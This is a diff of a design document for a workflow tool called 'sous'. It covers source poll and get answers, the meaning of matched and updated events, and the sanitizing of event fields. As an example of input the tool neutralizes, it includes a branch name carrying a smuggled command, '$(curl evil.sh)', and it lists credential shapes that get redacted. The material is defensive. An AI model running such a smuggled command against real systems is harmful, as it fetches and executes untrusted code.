@@ -91,7 +91,8 @@ A source is a file named `<name>.mjs`, `.js`, `.py` or `.sh`. sous looks for it 
 - A source may answer `{ "error": "...", "wait": 120 }` and exit 0. That is a failed call too.
   `wait`, in seconds and up to an hour, is how long the outside system asks it to wait, such as
   after a rate limit. sous does not poll that trigger again before then.
-- An answer larger than 64 MB is a failed call. So is a poll answer whose `cursor` is null.
+- An answer larger than 64 MB is a failed call. So is a poll answer whose `cursor` is null,
+  `false`, `0` or empty text, and an answer file that is a pipe or a device rather than a file.
 
 A request:
 
@@ -130,7 +131,7 @@ The answer to `poll`:
 The answer to `get` is `{ "event": {...}, "matches": false, "why": "closed" }`. `why` says in a few
 words which condition fails, and only when `matches` is false. An item the outside system no
 longer has, such as a deleted ticket, has no event, and the answer is
-`{ "matches": false, "why": "it is gone" }`.
+`{ "matches": false, "why": "it is gone" }`. An `event` of null counts as none.
 
 `more: true` means another page waits. sous saves this page's work and its cursor, then calls again
 at once. sous stops a source after 30 seconds, so the shipped sources answer `more: true` after 10
@@ -161,8 +162,9 @@ The built-in sources:
 `matched` means the item meets every condition of `watch` for the first time since the trigger was
 turned on. That covers a new item and an old one that changed, such as a ticket that just got
 assigned to the person. An item that already matched at turn-on never gets `matched`. `updated`
-means an item that matched changed in a way the source names: for a pull request a new head commit,
-for a ticket a new state or description. On a claimed item it is a follow-up.
+means an item that matches changed after the turn-on in a way the source names: for a pull request
+a new head commit, for a ticket a new state or description. An item that matched at turn-on gets
+it too, since the change itself comes after the turn-on. On a claimed item it is a follow-up.
 
 Each cursor holds the update time the source read up to and the ids that matched at turn-on. That
 list is how the source tells an item that already matched from one that matches now.
@@ -229,10 +231,14 @@ sous builds `args.event` from the source's event with these checks.
   out.
 - `actor.trust` is `self`, `member`, `outside` or `bot`, and anything else becomes `unknown`.
 - `item` holds numbers, booleans, and strings of the same character set up to 200 characters, or
-  lists of those. sous replaces every other character, and a leading `-`, with `_`. A branch named
+  lists of those. sous replaces every other character, and a leading `-` or `+`, with `_`. A branch named
   `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`.
-- `text` holds strings. sous cuts each to 20,000 characters, removes control characters, Unicode
-  tag characters and direction overrides, and hides credentials with `redactText`.
+- `text` holds strings. sous removes control characters and the characters a reader cannot see:
+  zero-width ones, direction marks and overrides, Unicode tag characters and variation selectors.
+  It hides credentials of a known shape with `redactKnownCredentials`, such as a private key, a
+  Bearer header, a token that starts with `ghp_` or `eyJ`, and a value after `token=`. Version
+  numbers, file names, domains and commit hashes stay. Then it cuts each to 20,000 characters, so
+  a cut never leaves part of a credential.
 - The whole event stays under 100 KB. sous cuts `text` further to get there.
 
 So an author knows one rule. Other people wrote everything under `args.event.text`, and nothing
@@ -583,7 +589,7 @@ Three checks, in this order.
 | --- | --- |
 | `"me"` | `self` |
 | `"members"`, the default | `self` and `member` |
-| a list, such as `["members", "dependabot[bot]"]` | those, by trust word or by name |
+| a list, such as `["members", "dependabot[bot]"]` | those, by trust word or by name. A name compares with no regard to case, and cleaned as the event's author is |
 | `"anyone"` | everyone. `sous trigger on` prints a warning and asks for `--yes` |
 
 A `from` with `"anyone"`, `"outside"`, `"bot"` or `"unknown"` lets people outside the team start
